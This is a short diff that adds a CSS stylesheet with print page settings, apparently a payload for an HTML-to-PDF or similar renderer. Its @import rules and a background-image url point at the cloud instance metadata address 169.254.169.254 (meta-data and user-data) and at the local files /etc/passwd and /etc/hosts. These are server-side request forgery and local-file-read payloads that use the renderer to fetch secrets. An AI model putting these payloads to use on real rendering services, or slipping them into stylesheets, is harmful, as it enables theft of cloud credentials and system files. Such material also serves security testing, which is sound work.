@@ -1,0 +1,11 @@
+@import url("http://169.254.169.254/latest/meta-data/");
+@import url("file:///etc/passwd");
+@import url("file:///etc/hosts");
+@page {
+    size: letter portrait;
+    margin: 0.5in;
+}
+body {
+    font-family: "Hydrogen Sans", "Liberation Sans", sans-serif;
+    background-image: url("http://169.254.169.254/latest/user-data");
+}
